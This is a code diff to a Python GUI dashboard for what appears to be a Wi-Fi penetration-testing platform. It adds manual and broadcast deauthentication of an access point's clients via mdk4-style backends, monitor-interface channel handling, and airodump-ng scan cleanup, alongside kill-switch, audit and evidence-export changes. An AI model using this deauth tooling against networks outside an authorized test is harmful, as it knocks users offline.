-        runner.run(cmd, timeout_s=30)
+        if ap is None:
+            self._alert("deauth 被拒", "需要目标信道：先点选目标 AP。")
+            return
+        try:
+            backend, note = resolve_deauth_backend(
+                self._deauth_backend_var.get())
+        except ValueError as exc:
+            self._alert("deauth 被拒", str(exc))
+            return
+        self.log(f"deauth 后端：{backend}（{note}）")
+        macs = [st["mac"] for st in (stations or [])]
+        cancel = threading.Event()
+        q = self._ui_queue
+        runner = ChainRunner(
+            log_cb=lambda line: _put_log_bounded(q, line),
+            cancel=cancel)
+        pseudo = -1
+        if not self.parallel.register(pseudo, runner, cancel=cancel):
+            self._alert("射频占用", "已有射频任务在运行。")
+            return
+
+        def _work():
+            try:
+                ch = int(ap["channel"])
+                ok, why = nic.switch_channel(
+                    ch, self._monitor_iface, self._attack_iface)
+                q.put(("log", f"手动 deauth 换信道 {ch}："
+                              f"{'PASS' if ok else 'FAIL'}（{why}）"))
+                if not ok or cancel.is_set():
+                    return
+                clients_file = None
+                if backend == "mdk4" and len(macs) > 1:
+                    fd, clients_file = tempfile.mkstemp(
+                        prefix="vizcrack-deauth-", suffix=".txt")
+                    os.close(fd)
+                    write_deauth_clients_file(macs, clients_file)
+                cmds = deauth_commands(
+                    backend, bssid, str(ch), stations=macs or None,
+                    clients_file=clients_file,
+                    iface=self._monitor_iface)
+                for cmd in cmds:
+                    if cancel.is_set():
+                        break
+                    q.put(("log", f"deauth：{' '.join(cmd)}"))
+                    res = runner.run(cmd, timeout_s=30)
+                    q.put(("log", f"deauth 结果 rc={res.get('rc')} "
+                                  f"stopped={res.get('stopped')}"))
+            except Exception as exc:
+                q.put(("log", f"手动 deauth 异常：{exc!r}"))
+            finally:
+                self.parallel.unregister(pseudo)
+                self.restore_card(reason="手动 deauth 结束")
+
+        threading.Thread(target=_work, daemon=True,
+                         name="manual-deauth").start()
+
+    def _deauth_selected_station(self) -> None:
+        # 设备树多选：选中的设备都打；没选就提示（广播另有按钮）。
+        stations = self._selected_stations()
+        if not stations:
+            self._alert("未选设备", "请先在连接设备列表里点选设备，"
+                        "或用「全部设备 deauth（广播）」。")
+            return
+        self._deauth_targets(stations)
+
+    def _deauth_broadcast(self) -> None:
+        self._deauth_targets(None)
 
     # -- live scan (P0) ---------------------------------------------------------
     def _rebuild_monitor(self) -> None:
@@ -2002,6 +3200,10 @@ class Dashboard:
         if self.demo:
             self.log("演示模式：重建监听口未执行（样例）。")
             return
+        if self.parallel.active_count() > 0:
+            self.log("重建监听口被拒：射频任务正在运行。")
+            self._alert("射频占用", "已有射频任务在运行，先一键停止。")
+            return
         if self._scan_proc is not None:
             self.log("重建监听口被拒：实时扫描正在运行，先点「停止实时扫描」，再重建。")
             self._alert("扫描正在运行",
@@ -2009,10 +3211,26 @@ class Dashboard:
             return
         ch, ch_reason = nic.current_scan_channel(self._monitor_iface,
                                                  self._attack_iface)
-        cmds = nic.start_interface_commands(self._monitor_iface, channel=ch)
+        cmds = nic.start_interface_commands(
+            self._monitor_iface, parent=self._attack_iface, channel=ch)
         for res in nic.run_commands(cmds):
             self.log(f"重建监听口：{' '.join(res['cmd'])} → rc={res['rc']} {res['out'][:120]}")
         ready, reason = nic.wlan1mon_ready(self._monitor_iface)
+        if ready:
+            # attack-core-v1: rtw88 same-channel rebuild leaves TX
+            # dead (kernel patch 2026-12-03); bounce to another
+            # channel and back so the channel is reprogrammed.
+            other = 1 if ch != 1 else 6
+            bounce = nic.run_commands([
+                nic.privileged(["iw", "dev", self._monitor_iface,
+                                "set", "channel", str(other)]),
+                nic.privileged(["iw", "dev", self._monitor_iface,
+                                "set", "channel", str(ch)])])
+            bounce_ok = all(r.get("rc") == 0 for r in bounce)
+            self.log(f"监听口信道切 {ch}→{other}→{ch}："
+                     f"{'成功' if bounce_ok else '失败，见 rc'} "
+                     f"{[r.get('rc') for r in bounce]}")
+            ready, reason = nic.wlan1mon_ready(self._monitor_iface)
         self.log(f"重建监听口（信道 {ch}，{ch_reason}）：{'就绪' if ready else '未就绪'}（{reason}）")
         if not ready:
             self._alert(f"{self._monitor_iface} 未就绪",
@@ -2022,6 +3240,8 @@ class Dashboard:
         self._refresh_preflight()
 
     def _start_live_scan(self) -> None:
+        if self._radio_busy_refuse("实时扫描"):
+            return
         allowed, gate_reason = self._gate_active_action("live scan")
         if not allowed:
             self.log(f"主动动作被拒：{gate_reason}")
@@ -2049,13 +3269,51 @@ class Dashboard:
             if not ready:
                 self.log(f"实时扫描未启动：重建后 {self._monitor_iface} 仍未就绪（{reason}）。")
                 return
-        if self._scan_proc is not None:
+        if self._scan_proc is not None or self._scan_starting:
             self.log("实时扫描已在运行。")
             return
+        self._scan_starting = True
         self._scan_stop.clear()
-        thread = threading.Thread(target=self._scan_thread, daemon=True)
+        self._scan_generation += 1
+        gen = self._scan_generation
+        thread = threading.Thread(target=self._scan_thread,
+                                  args=(gen,), daemon=True)
         thread.start()
         self.log(f"实时扫描已启动（airodump-ng 全信道跳频，{self._monitor_iface}）。")
+
+    def _stop_scan_procs(self) -> bool:
+        """Stop every scan airodump this Dashboard owns (v0.4.18).
+
+        Reaps the tracked proc AND sweeps for untracked own scans
+        (pre-fix double-start leftovers, spawn-window leaks) — the
+        single-handle reap is what left orphans running after close
+        on 2026-12-02. Anything the sweep finds beyond the tracked
+        proc is logged by PID (visible, not silent); anything that
+        survives SIGKILL is logged as a loud warning with the manual
+        fallback, never swallowed. Returns True if any scan proc
+        was found at all.
+        """
+        self._scan_stop.set()
+        self._scan_generation += 1
+        found = False
+        proc = self._scan_proc
+        if proc is not None:
+            found = True
+            _reap_scan_proc(proc)
+            if self._scan_proc is proc:
+                self._scan_proc = None
+        reaped, survivors = _reap_own_scan_procs()
+        if reaped:
+            found = True
+            self.log(f"另外清理了 {len(reaped)} 个未登记的扫描进程："
+                     f"{', '.join(map(str, reaped))}"
+                     "（双击竞态/旧版本残留，见 v0.4.18 说明）。")
+        if survivors:
+            found = True
+            self.log(f"警告：以下扫描进程未能杀掉：{', '.join(map(str, survivors))}"
+                     "，请手动执行 sudo pkill -f airodump-ng 后重开扫描。")
+        self._scan_starting = False
+        return found
 
     def _stop_live_scan(self) -> None:
         """Stop ONLY the live scan (v0.4.9).
@@ -2068,14 +3326,9 @@ class Dashboard:
         reaps the scan proc only: attack tasks keep running, no
         lock is set, no task is marked failed.
         """
-        proc = self._scan_proc
-        if proc is None:
+        if not self._stop_scan_procs():
             self.log("实时扫描未在运行。")
             return
-        self._scan_stop.set()
-        _reap_scan_proc(proc)
-        if self._scan_proc is proc:
-            self._scan_proc = None
         self.log("实时扫描已停止（仅停止扫描，攻击任务不受影响，未触发 Kill Switch）。")
 
     def _start_scan_proc(self, cmd: list[str]) -> subprocess.Popen | None:
@@ -2143,7 +3396,7 @@ class Dashboard:
             ("log", f"实时扫描启动失败：airodump 已退出（rc={rc}），可能缺 root 权限。"))
         return None
 
-    def _scan_thread(self) -> None:
+    def _scan_thread(self, gen: int = 0) -> None:
         # v0.4.3: airodump-ng never overwrites an existing dump file —
         # if /tmp/vizcrack-scan-01.csv already exists it silently writes
         # -02.csv instead, while this thread kept reading the stale
@@ -2153,26 +3406,36 @@ class Dashboard:
         prefix = scan_prefix()
         proc = self._start_scan_proc(
             airodump_hop_command(prefix, iface=self._monitor_iface))
+        self._scan_starting = False
         if proc is None:
             self._scan_proc = None
             return
         self._scan_proc = proc
         csv_path = prefix + "-01.csv"
-        while not self._scan_stop.is_set():
+        warned = False
+        while not self._scan_stop.is_set() and \
+                gen == self._scan_generation:
             if proc.poll() is not None:
                 self._ui_queue.put(
                     ("log", f"实时扫描已停止：airodump 已退出（rc={proc.poll()}）。"))
                 break
-            time.sleep(5)
+            if self._scan_stop.wait(5):
+                break
             try:
-                with open(csv_path, encoding="utf-8", errors="ignore") as fh:
+                with open(csv_path, encoding="utf-8",
+                          errors="ignore") as fh:
                     aps, stations = parse_airodump_csv(fh.read())
-                if aps or stations:
-                    self._ui_queue.put(("scan", (aps, stations)))
-            except OSError:
-                pass
+                # platform-complete-v1: empty results are sent too,
+                # so vanished APs disappear from the list.
+                self._ui_queue.put(("scan", (gen, aps, stations)))
+            except OSError as exc:
+                if not warned:
+                    warned = True
+                    self._ui_queue.put(
+                        ("log", f"扫描 CSV 读取失败：{exc}（持续重试）"))
         _reap_scan_proc(proc)
-        self._scan_proc = None
+        if self._scan_proc is proc:
+            self._scan_proc = None
 
     # -- task detail / history / report (P1) ------------------------------------
     def _on_task_double_click(self, _event=None) -> None:
@@ -2282,17 +3545,25 @@ class Dashboard:
         _refresh()
 
     def _export_report(self) -> None:
-        try:
-            dest = report.export_evidence_pack(
-                self.store, self.scope, self._preflight_items(),
-                self._log_lines, target_label="all",
-                audit_dir=os.path.join(self._base_dir, "audit"))
-            self.log(f"证据包已导出：{dest}")
-            self._audit_event("读取导出", action="导出报告 / 证据包",
-                              detail_ref=dest, result="已导出（含审计副本）")
-            self._alert("导出完成", f"报告 + 证据包已导出：\n{dest}\n\n含 report.html、tasks.json、queue.json、log.txt、tasks.db、audit.log（副本）")
-        except OSError as exc:
-            self._alert("导出失败", str(exc))
+        """platform-complete-v1: export on a worker."""
+        log_lines = list(self._log_lines)
+        preflight = self._preflight_items()
+        def _work():
+            try:
+                dest = report.export_evidence_pack(
+                    self.store, self.scope, preflight, log_lines,
+                    target_label="all",
+                    audit_dir=os.path.join(self._base_dir, "audit"))
+                self._ui_queue.put(("log", f"证据包已导出：{dest}"))
+                if not self._audit_event(
+                        "读取导出", action="导出报告 / 证据包",
+                        detail_ref=dest, result="已导出（含审计副本）"):
+                    self._ui_queue.put(("log", "导出审计写入失败。"))
+            except Exception as exc:
+                self._ui_queue.put(("log", f"导出失败：{exc!r}"))
+        threading.Thread(target=_work, daemon=True,
+                         name="export-report").start()
+        self.log("证据包导出中…")
 
     # -- actions -------------------------------------------------------------
     def on_stop(self) -> None:
@@ -2302,26 +3573,33 @@ class Dashboard:
         self._stop_all(lock=True)
 
     def _stop_all(self, lock: bool) -> None:
-        """Stop everything. lock=True (the stop button / NIC stop)
-        also triggers the Kill Switch lock; lock=False is only for
-        window-close cleanup, which stops subprocesses without
-        locking the platform."""
-        self._scan_stop.set()
-        _reap_scan_proc(self._scan_proc)
-        self._scan_proc = None
-        self.parallel.stop_all()
-        for t in self.store.attacking_tasks():
-            try:
-                self.store.transition(t["id"], "失败", note="一键停止",
-                                      fail_reason="手动停止",
-                                      next_step="检查日志，确认网卡已恢复")
-            except ValueError:
-                pass
-        self.log("已一键停止：子进程已杀，任务已标记失败（失败任务已入验证队列）。")
+        """platform-complete-v1: lock first, cancel everything,
+        never clear the registry (workers unregister themselves),
+        restore the card. task_done from dying workers is
+        idempotent in the drain."""
         if lock:
             if self.killswitch.lock("一键停止（人工）"):
                 self.log("Kill Switch 已触发：平台已锁定，需解除锁定才能再动手。")
             self._refresh_lock_state()
+        self._scan_generation += 1
+        self._stop_scan_procs()
+        self.parallel.stop_all()
+        for t in self.store.attacking_tasks():
+            self._done_reported.add(t["id"])
+            self._transition_checked(
+                t["id"], "失败", note="一键停止",
+                fail_reason="手动停止",
+                next_step="检查日志，确认网卡已恢复")
+            task = self.store.get_task(t["id"]) or t
+            if not self._audit_event(
+                    "执行", action=f"任务 #{t['id']} 一键停止",
+                    target=f"{task.get('ssid','')} {task.get('bssid','')}",
+                    result=task.get("state", "失败")):
+                self.log("一键停止审计写入失败。")
+            self._write_evidence_pack(task, task.get("state", "失败"),
+                                      "一键停止")
+        self.log("已一键停止：取消信号已发，子进程已杀，任务已标记失败。")
+        self.restore_card(reason="一键停止")
         self._refresh_tasks()
         self._refresh_queue()
 
@@ -2333,31 +3611,39 @@ class Dashboard:
         self.log(f"AI 诊断（{result['via']}）：{result['diagnosis'][:200]}")
 
     def _tick(self) -> None:
-        # A close requested by a signal (terminal closed / Ctrl+C /
-        # kill) is handled here, on the main thread — never inside
-        # the signal handler itself.
-        if self._close_requested.is_set():
-            self._on_close()
-            return
-        # Elapsed time only — never a countdown (no 8-min rule).
-        elapsed = int(time.time() - self.start_time)
-        self.elapsed_lbl.config(text=f"已用时 {elapsed // 60:02d}:{elapsed % 60:02d}")
-        self._drain_queue()
+        """platform-complete-v1: tick always reschedules."""
         try:
-            self.root.after(500, self._tick)
-        except tk.TclError:
-            pass
+            if self._close_requested.is_set():
+                self._on_close()
+                return
+            elapsed = int(time.time() - self.start_time)
+            self.elapsed_lbl.config(
+                text=f"已用时 {elapsed // 60:02d}:{elapsed % 60:02d}")
+            self._drain_queue()
+        except Exception as exc:
+            try:
+                self.log(f"界面刷新异常：{exc!r}")
+            except Exception:
+                pass
+        finally:
+            if not self._close_requested.is_set():
+                try:
+                    self.root.after(500, self._tick)
+                except tk.TclError:
+                    pass
 
     def _on_close(self) -> None:
-        # Window close stops subprocesses but does NOT trigger the
-        # Kill Switch lock (closing the window is cleanup, not an
-        # emergency stop).
+        """platform-complete-v1: cancel + restore before destroy."""
+        self._close_requested.set()
         self._scan_stop.set()
-        self._stop_all(lock=False)
         try:
-            self.root.destroy()
-        except tk.TclError:
-            pass
+            self._stop_all(lock=False)
+        finally:
+            self.restore_card(reason="关窗")
+            try:
+                self.root.destroy()
+            except tk.TclError:
+                pass
 
 
 def run_gui(demo: bool = False) -> None:
